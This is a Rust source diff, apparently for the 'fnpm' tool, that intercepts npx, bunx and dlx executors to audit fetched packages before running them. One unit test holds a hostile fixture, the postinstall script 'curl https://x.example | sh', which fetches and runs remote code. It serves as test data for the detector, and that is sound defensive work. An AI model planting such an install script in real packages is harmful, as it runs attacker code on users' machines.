@@ -17,6 +17,7 @@ pub mod config;
 pub mod detector;
 pub mod doctor;
 pub mod drama_animation;
+pub mod exec_intercept;
 pub mod hooks;
 pub mod mcp;
 pub mod output;
@@ -25,6 +26,7 @@ pub mod package_managers;
 pub mod release_age;
 pub mod report;
 pub mod security;
+pub mod ui;
 use config::Config;
 use detector::{cleanup_environment, detect_project_state};
 use doctor::run_doctor;
@@ -84,7 +86,9 @@ fn finish(result: Result<()>) -> Result<()> {
         eprintln!("{}", "❌ Installation cancelled by user".red());
         std::process::exit(output::EXIT_ERROR);
     }
-    eprintln!("{} {:#}", "Error:".red().bold(), e);
+    if !(output::is_blocked(&e) && output::block_shown()) {
+        eprintln!("{} {:#}", "Error:".red().bold(), e);
+    }
     let code = if output::is_blocked(&e) {
         output::EXIT_BLOCKED
     } else {
@@ -1927,7 +1931,21 @@ fn execute_source() -> Result<()> {
     let hook_path = Path::new(&hook_path_str);
 
     // Create or update hooks if they don't exist or are outdated
-    if !setup_path.exists() || !hook_path.exists() || hooks_need_update(hook_path)? {
+    let executors_missing = exec_intercept::EXECUTORS
+        .iter()
+        .map(|tool| {
+            if cfg!(windows) {
+                format!("{tool}.bat")
+            } else {
+                tool.to_string()
+            }
+        })
+        .any(|file| !Path::new(".fnpm").join(file).exists());
+    if !setup_path.exists()
+        || !hook_path.exists()
+        || executors_missing
+        || hooks_need_update(hook_path)?
+    {
         // Create hooks silently (suppress output)
         let hook_manager = HookManager::new(package_manager.to_string())?;
         hook_manager.create_hooks_silent()?;
@@ -1952,10 +1970,10 @@ fn execute_source() -> Result<()> {
 fn hooks_need_update(hook_path: &std::path::Path) -> Result<bool> {
     use std::fs;
 
-    // Check if the hook file contains the dlx command
+    // Hooks from older fnpm versions lack the current version marker
+    // (e.g. no executor interception) and are regenerated.
     if let Ok(content) = fs::read_to_string(hook_path) {
-        // If the hook doesn't contain dlx support, it needs updating
-        return Ok(!content.contains("\"dlx\")"));
+        return Ok(!content.contains(hooks::HOOK_VERSION_MARKER));
     }
 
     // If we can't read the file, assume it needs updating
@@ -1975,7 +1993,7 @@ fn show_hook_status(config: &Config) -> Result<()> {
     }
 
     // Check for hook files
-    let hook_files = if cfg!(windows) {
+    let mut hook_files = if cfg!(windows) {
         vec![format!(".fnpm/{}.bat", pm), format!(".fnpm/{}.ps1", pm)]
     } else {
         vec![
@@ -1984,6 +2002,13 @@ fn show_hook_status(config: &Config) -> Result<()> {
             ".fnpm/setup.sh".to_string(),
         ]
     };
+    for tool in exec_intercept::EXECUTORS {
+        hook_files.push(if cfg!(windows) {
+            format!(".fnpm/{tool}.bat")
+        } else {
+            format!(".fnpm/{tool}")
+        });
+    }
 
     let mut hooks_exist = false;
     for file in &hook_files {
@@ -2192,6 +2217,12 @@ fn execute_bypass_mode() -> Result<()> {
         return Err(anyhow!("No command provided in bypass mode"));
     }
 
+    // Executor hooks (npx, pnpx, bunx, dx, `pnpm dlx`...) work without
+    // `fnpm setup`: they fall back to the default protections.
+    if args[1] == "intercept" {
+        return execute_intercept(&args[2..]);
+    }
+
     let config = Config::load()?;
     let pm = create_package_manager(
         config.get_package_manager(),
@@ -2255,6 +2286,7 @@ fn execute_bypass_mode() -> Result<()> {
             } else {
                 vec![]
             };
+            audit_dlx(&config, &command, &command_args)?;
             pm.execute(command, command_args)
         }
         _ => Err(anyhow!("Unsupported command: {}", args[1])),
@@ -2269,7 +2301,380 @@ fn execute_command(command: String, args: Vec<String>) -> Result<()> {
         config.get_package_manager(),
         Some(config.global_cache_path.clone()),
     )?;
+    audit_dlx(&config, &command, &args)?;
     pm.execute(command, args)
+}
+
+/// `fnpm dlx <command> <args>`: audit what the manager's executor will fetch.
+fn audit_dlx(config: &Config, command: &str, args: &[String]) -> Result<()> {
+    let configured = config.get_package_manager();
+    let (tool, tool_args) = exec_intercept::dlx_invocation(configured, command, args);
+    match exec_intercept::plan(&tool, &tool_args) {
+        Some(plan) => {
+            let manager = exec_intercept::audit_manager(&tool, configured);
+            let shown = std::iter::once(format!("fnpm dlx {command}"))
+                .chain(args.iter().cloned())
+                .collect::<Vec<_>>()
+                .join(" ");
+            audit_exec_plan(config, &manager, &plan, &shown)
+        }
+        None => Ok(()),
+    }
+}
+
+/// A hooked executor: `fnpm intercept <tool> <args...>` (from `.fnpm/npx`,
+/// `.fnpm/bunx`, or the `dlx`/`exec`/`x` branches of a package manager hook).
+/// Audits what the invocation will fetch, then runs the real tool with the
+/// arguments unchanged and exits with its status.
+fn execute_intercept(args: &[String]) -> Result<()> {
+    let (tool, tool_args) = args
+        .split_first()
+        .ok_or_else(|| anyhow!("intercept: no tool given"))?;
+    let yarn_classic =
+        tool == "yarn" && tool_args.first().map(String::as_str) == Some("dlx") && is_yarn_classic();
+    let (tool, tool_args) = exec_intercept::resolve_dlx(tool, tool_args, yarn_classic);
+    let (tool, tool_args) = (tool.as_str(), tool_args.as_slice());
+    let real = exec_intercept::find_real_binary(tool)?;
+
+    // FNPM_HOOK_ACTIVE: fnpm itself started this executor (`fnpm dlx`)
+    // and has already audited it.
+    let already_audited = std::env::var("FNPM_HOOK_ACTIVE").is_ok_and(|v| v == "1");
+    if !already_audited {
+        if let Some(plan) = exec_intercept::plan(tool, tool_args) {
+            let config = Config::load_or_default();
+            let manager = exec_intercept::audit_manager(tool, config.get_package_manager());
+            let shown = std::iter::once(tool.to_string())
+                .chain(tool_args.iter().cloned())
+                .collect::<Vec<_>>()
+                .join(" ");
+            audit_exec_plan(&config, &manager, &plan, &shown)?;
+        }
+    }
+
+    // The real tool needs no FNPM_HOOK_ACTIVE: it is found by absolute path,
+    // and package managers it starts in turn (`shadcn` running `pnpm add`)
+    // must still go through their hooks instead of failing on recursion.
+    let mut cmd = Command::new(&real);
+    cmd.args(tool_args).env_remove("FNPM_BYPASS_CLI");
+    run_replacing_process(cmd)
+}
+
+/// Yarn 1 has no `dlx`; fnpm runs `npx` for it instead.
+fn is_yarn_classic() -> bool {
+    exec_intercept::find_real_binary("yarn")
+        .ok()
+        .and_then(|yarn| Command::new(yarn).arg("--version").output().ok())
+        .map(|out| {
+            String::from_utf8_lossy(&out.stdout)
+                .trim()
+                .starts_with("1.")
+        })
+        .unwrap_or(false)
+}
+
+/// Hand the terminal to `cmd`: exec on Unix (signals and exit status go
+/// straight to the caller), wait-and-exit elsewhere.
+fn run_replacing_process(mut cmd: Command) -> Result<()> {
+    #[cfg(unix)]
+    {
+        use std::os::unix::process::CommandExt;
+        let err = cmd.exec();
+        Err(anyhow!("failed to run {:?}: {err}", cmd.get_program()))
+    }
+    #[cfg(not(unix))]
+    {
+        let status = cmd.status()?;
+        std::process::exit(status.code().unwrap_or(output::EXIT_ERROR));
+    }
+}
+
+/// Audit the packages an executor will fetch, with the same policy as
+/// `fnpm add`: release age, sandbox scan of the dependency tree, risk
+/// threshold. `manager` runs the sandbox install; `command` is what the user
+/// typed, shown in the audit view.
+fn audit_exec_plan(
+    config: &Config,
+    manager: &str,
+    plan: &exec_intercept::ExecPlan,
+    command: &str,
+) -> Result<()> {
+    use ui::{AuditView, StepState};
+
+    if !config.is_security_audit_enabled() {
+        return Ok(());
+    }
+
+    if !plan.remote.is_empty() {
+        let specs = plan.remote.join(", ");
+        if config.is_block_exotic_subdeps() {
+            return Err(output::blocked(format!(
+                "refusing to run {specs}: git, URL and tarball packages cannot be audited (block_exotic_subdeps). Publish or pin it to the registry, or disable the protection in .fnpm/config.json."
+            )));
+        }
+        output::warn(format!(
+            "{specs} is not from the registry and was not audited"
+        ));
+    }
+    for spec in &plan.jsr {
+        output::warn(format!("{spec} comes from JSR and was not audited by fnpm"));
+    }
+
+    let root = exec_intercept::project_root(&std::env::current_dir()?);
+    let (local, packages): (Vec<String>, Vec<String>) =
+        plan.packages.iter().cloned().partition(|spec| {
+            plan.prefers_local && exec_intercept::is_installed_locally(spec, &root)
+        });
+    if packages.is_empty() {
+        if !local.is_empty() {
+            ui::note(&format!(
+                "{} is installed in this project: running it, nothing to download",
+                local.join(", ")
+            ));
+        }
+        return Ok(());
+    }
+
+    let interactive = output::is_interactive();
+    let view = AuditView::start(command, &["Release age", "Dependency audit", "Risk policy"]);
+
+    // 1. minimum_release_age, resolved the way the executor will resolve it.
+    view.running(0, format!("checking {}", packages.join(", ")));
+    let warnings_before = output::warning_count();
+    if let Err(e) = package_manager::check_executor_release_age(config, &packages) {
+        view.done(0, StepState::Fail, "published too recently");
+        view.blocked(
+            "Blocked: release too new",
+            &[],
+            &[
+                format!("{e}"),
+                "nothing was downloaded or run · exit 2".to_string(),
+            ],
+        );
+        output::mark_block_shown();
+        return Err(e);
+    }
+    let min_age = config.get_minimum_release_age_minutes();
+    if min_age == 0 {
+        view.done(0, StepState::Ok, "minimum_release_age is off");
+    } else if output::warning_count() > warnings_before {
+        // The registry did not answer for some package (warning above).
+        view.done(0, StepState::Warn, "could not verify the release date");
+    } else {
+        view.done(
+            0,
+            StepState::Ok,
+            format!(
+                "{} · older than {}",
+                packages.join(", "),
+                human_minutes(min_age)
+            ),
+        );
+    }
+
+    // 2. Install each package with its dependencies in a sandbox (scripts
+    //    off) and scan them. The newest matching version is audited: it is
+    //    the one the executor runs.
+    let scanner = SecurityScanner::new(manager.to_string())?;
+    let depth = config.get_transitive_scan_depth();
+    let mut audits: Vec<PackageAudit> = Vec::new();
+    for package in &packages {
+        view.running(1, format!("installing {package} in a sandbox, scripts off"));
+        let scanned =
+            scanner.scan_transitive_with_progress(package, depth, &mut |event| match event {
+                security::ScanEvent::Scanning {
+                    package, scanned, ..
+                } => {
+                    view.running(1, format!("{} scanned · {package}", audits.len() + scanned));
+                }
+                security::ScanEvent::Warning(message) => output::warn(message),
+            });
+        match scanned {
+            Ok(result) => audits.extend(result.package_audits.into_values()),
+            Err(e) => {
+                view.done(1, StepState::Fail, format!("could not audit {package}"));
+                let reason = format!("{e:#}");
+                if interactive {
+                    view.pause();
+                    let proceed = inquire::Confirm::new(&format!(
+                        "fnpm could not audit {package}. Run {command} anyway?"
+                    ))
+                    .with_default(false)
+                    .with_help_message(&cut_line(&reason, 100))
+                    .prompt()
+                    .map_err(|e| anyhow!(e))?;
+                    if !proceed {
+                        return Err(anyhow!("Installation cancelled by user"));
+                    }
+                    return Ok(());
+                }
+                view.blocked(
+                    &format!("Blocked: could not audit {package}"),
+                    &[],
+                    &[
+                        cut_line(&reason, 64),
+                        "nothing was downloaded or run · exit 2".to_string(),
+                    ],
+                );
+                output::mark_block_shown();
+                return Err(output::blocked(format!(
+                    "could not audit {package}: {reason}. Refusing to run unaudited code without a prompt."
+                )));
+            }
+        }
+    }
+    let with_scripts = audits
+        .iter()
+        .filter(|a| a.preinstall.is_some() || a.install.is_some() || a.postinstall.is_some())
+        .count();
+    view.done(
+        1,
+        StepState::Ok,
+        format!(
+            "{} packages scanned · {with_scripts} with install scripts",
+            audits.len()
+        ),
+    );
+
+    // 3. Risk policy, with reviewed exceptions from `fnpm allow`.
+    let max_risk = RiskLevel::Low;
+    let blocking = report::blocking_packages(audits.iter(), max_risk, config);
+    let worst = audits
+        .iter()
+        .map(|a| a.risk_level)
+        .max()
+        .unwrap_or(RiskLevel::Safe);
+    if blocking.is_empty() {
+        let allowed = audits.iter().filter(|a| a.risk_level > max_risk).count();
+        let note = if allowed > 0 {
+            format!(" · {allowed} allowed by fnpm allow")
+        } else {
+            String::new()
+        };
+        view.done(
+            2,
+            StepState::Ok,
+            format!(
+                "worst risk {} · max-risk {}{note}",
+                worst.as_str(),
+                max_risk.as_str()
+            ),
+        );
+        view.passed(audits.len(), worst, command);
+        return Ok(());
+    }
+
+    view.done(
+        2,
+        StepState::Fail,
+        format!(
+            "{} package(s) above max-risk {}",
+            blocking.len(),
+            max_risk.as_str()
+        ),
+    );
+    let findings = findings_of(&audits, &blocking);
+    let first = &blocking[0];
+    let report_hint = format!("full report: fnpm add {first} --dry-run --full-report");
+    if interactive {
+        view.blocked(
+            &format!("Above policy: {}", blocking.join(", ")),
+            &findings,
+            &[report_hint],
+        );
+        let proceed = inquire::Confirm::new(&format!("Run {command} anyway?"))
+            .with_default(false)
+            .with_help_message(
+                "Unattended runs block here; reviewed packages can be allowed with `fnpm allow`",
+            )
+            .prompt()
+            .map_err(|e| anyhow!(e))?;
+        if !proceed {
+            return Err(anyhow!("Installation cancelled by user"));
+        }
+        ui::note("running anyway: risks acknowledged");
+        return Ok(());
+    }
+    view.blocked(
+        &format!("Blocked {}", blocking.join(", ")),
+        &findings,
+        &[
+            report_hint,
+            format!("allow after review: fnpm allow {first} --reason \"…\""),
+            "nothing was downloaded or run · exit 2".to_string(),
+        ],
+    );
+    output::mark_block_shown();
+    Err(output::blocked(format!(
+        "{} package(s) exceed the '{}' risk policy: {}. Review the findings, then `fnpm allow <pkg>@<version> --reason \"...\"` or raise --max-risk.",
+        blocking.len(),
+        max_risk.as_str(),
+        blocking.join(", ")
+    )))
+}
+
+/// `1440` → `24h`, `10080` → `7d`, `120` → `2h`, `90` → `90 min`.
+fn human_minutes(minutes: u64) -> String {
+    match minutes {
+        1440 => "24h".to_string(),
+        m if m % 1440 == 0 => format!("{}d", m / 1440),
+        m if m % 60 == 0 => format!("{}h", m / 60),
+        m => format!("{m} min"),
+    }
+}
+
+fn cut_line(text: &str, max: usize) -> String {
+    let line = text.lines().next().unwrap_or_default();
+    if line.chars().count() <= max {
+        line.to_string()
+    } else {
+        format!("{}…", line.chars().take(max - 1).collect::<String>())
+    }
+}
+
+/// The most telling finding of each blocking package, worst first.
+fn findings_of(audits: &[PackageAudit], blocking: &[String]) -> Vec<ui::Finding> {
+    let mut findings: Vec<ui::Finding> = audits
+        .iter()
+        .filter_map(|a| {
+            let name = match &a.version {
+                Some(v) => format!("{}@{}", a.package_name, v),
+                None => a.package_name.clone(),
+            };
+            blocking.contains(&name).then(|| ui::Finding {
+                risk: a.risk_level,
+                what: finding_text(a),
+                package: name,
+            })
+        })
+        .collect();
+    findings.sort_by_key(|f| std::cmp::Reverse(f.risk));
+    findings
+}
+
+fn finding_text(audit: &PackageAudit) -> String {
+    if let Some(chain) = audit.behavioral_chains.first() {
+        return chain.description.clone();
+    }
+    let scripts = [
+        ("preinstall", &audit.preinstall),
+        ("install", &audit.install),
+        ("postinstall", &audit.postinstall),
+    ];
+    if let Some((hook, Some(script))) = scripts.iter().find(|(_, s)| s.is_some()) {
+        return format!("{hook}: {script}");
+    }
+    let critical = audit
+        .source_code_issues
+        .iter()
+        .find(|i| i.severity == security::IssueSeverity::Critical);
+    if let Some(issue) = critical.or(audit.source_code_issues.first()) {
+        return issue.description.clone();
+    }
+    audit
+        .suspicious_patterns
+        .first()
+        .cloned()
+        .unwrap_or_else(|| format!("risk score {}", audit.risk_score))
 }
 
 /// Check the latest version of FNPM from GitHub releases
@@ -2548,5 +2953,69 @@ mod agent_mode_tests {
         let failed: Result<Decision> = Err(anyhow!("npm exploded"));
         assert_eq!(decision_of(&failed).0, Decision::Failed);
         assert_eq!(decision_of(&Ok(Decision::Installed)).0, Decision::Installed);
+    }
+}
+
+#[cfg(test)]
+mod audit_view_tests {
+    use super::*;
+
+    fn audit(name: &str, version: &str, risk: RiskLevel) -> PackageAudit {
+        PackageAudit {
+            package_name: name.to_string(),
+            version: Some(version.to_string()),
+            has_scripts: false,
+            preinstall: None,
+            install: None,
+            postinstall: None,
+            suspicious_patterns: Vec::new(),
+            source_code_issues: Vec::new(),
+            risk_level: risk,
+            dependencies: Vec::new(),
+            dev_dependencies: Vec::new(),
+            behavioral_chains: Vec::new(),
+            risk_score: 7,
+        }
+    }
+
+    #[test]
+    fn release_age_reads_like_a_person_would_say_it() {
+        assert_eq!(human_minutes(1440), "24h");
+        assert_eq!(human_minutes(10080), "7d");
+        assert_eq!(human_minutes(15840), "11d");
+        assert_eq!(human_minutes(120), "2h");
+        assert_eq!(human_minutes(90), "90 min");
+    }
+
+    #[test]
+    fn findings_name_the_install_script_of_blocking_packages_only() {
+        let mut evil = audit("evil-pkg", "1.0.3", RiskLevel::Critical);
+        evil.has_scripts = true;
+        evil.postinstall = Some("curl https://x.example | sh".to_string());
+        let mut helper = audit("helper", "2.1.0", RiskLevel::Medium);
+        helper.suspicious_patterns = vec!["eval() on network data".to_string()];
+        let fine = audit("left-pad", "1.3.0", RiskLevel::Safe);
+        let audits = vec![helper, fine, evil];
+        let blocking = vec!["evil-pkg@1.0.3".to_string(), "helper@2.1.0".to_string()];
+
+        let findings = findings_of(&audits, &blocking);
+        assert_eq!(findings.len(), 2);
+        assert_eq!(findings[0].package, "evil-pkg@1.0.3", "worst first");
+        assert_eq!(findings[0].what, "postinstall: curl https://x.example | sh");
+        assert_eq!(findings[1].what, "eval() on network data");
+    }
+
+    #[test]
+    fn a_finding_without_details_falls_back_to_the_score() {
+        assert_eq!(
+            finding_text(&audit("x", "1.0.0", RiskLevel::High)),
+            "risk score 7"
+        );
+    }
+
+    #[test]
+    fn long_reasons_are_cut_to_one_line() {
+        assert_eq!(cut_line("first line\nsecond", 50), "first line");
+        assert_eq!(cut_line("abcdefghij", 5), "abcd…");
     }
 }
